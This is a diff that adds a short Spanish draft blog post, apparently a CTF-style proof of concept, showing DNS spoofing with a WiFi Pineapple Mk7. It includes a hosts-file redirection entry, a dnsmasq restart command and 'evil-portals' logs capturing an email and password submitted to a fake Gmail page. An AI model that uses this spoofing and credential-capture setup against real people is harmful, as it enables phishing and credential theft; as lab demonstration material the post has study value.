@@ -1,0 +1,40 @@
+---
+title: "DNS Spoofing - POC"
+date: 2023-01-03
+summary: "Reto CTF que consiste en explicar cómo funciona el WiFi Pineapple Mk7 y su capacidad para realizar ataques de DNS spoofing. Se explora la modificación del archivo /etc/hosts y el cache DNS en un teléfono móvil."
+tags: [Hacking]
+image: "./life-of-a-dns-query.webp"
+draft: true
+---
+
+Hace poco me compré el WiFi Pineapple Mk7 de Hack5. Y voy a explicar como funciona los dns utilizando ilustraciones de *[Julia Evans (@b0rk)](https://wizardzines.com/)*
+
+![](./life-of-a-dns-query.webp)
+
+Update /etc/hosts
+
+⚠️ey!
+```
+# File: /etc/hosts
+# 
+#  
+192.168.0.10 doogle.es
+```
+Clear DNS cache
+
+
+```
+# killall dnsmasq && /etc/init.d/dnsmasq start
+```
+Vamos al movil
+
+![DNS Spoofing gmail.google.es](./iphone14_spoof.webp)
+
+y ahora de nuevo
+
+
+```
+evil-portals  | 172.18.0.1 - - [04/Jan/2023:19:40:05 +0000] "GET /assets/css/custom.css HTTP/1.1" 200 1263 "http://gmail.google.es/" "Mozilla/5.0 (iPhone; CPU iPhone OS 16_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.2 Mobile/15E148 Safari/604.1"
+
+evil-portals  | 172.18.0.1 - - [04/Jan/2023:19:40:53 +0000] "GET /controller.php?email=Iker%40prueba.es&password=TeNmUcHoCuIdAdO&hostname=&mac=&ip=172.18.0.1&target=http%3A%2F%2Fgmail.google.es%2F HTTP/1.1" 302 266 "http://gmail.google.es/" "Mozilla/5.0 (iPhone; CPU iPhone OS 16_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.2 Mobile/15E148 Safari/604.1"
+```
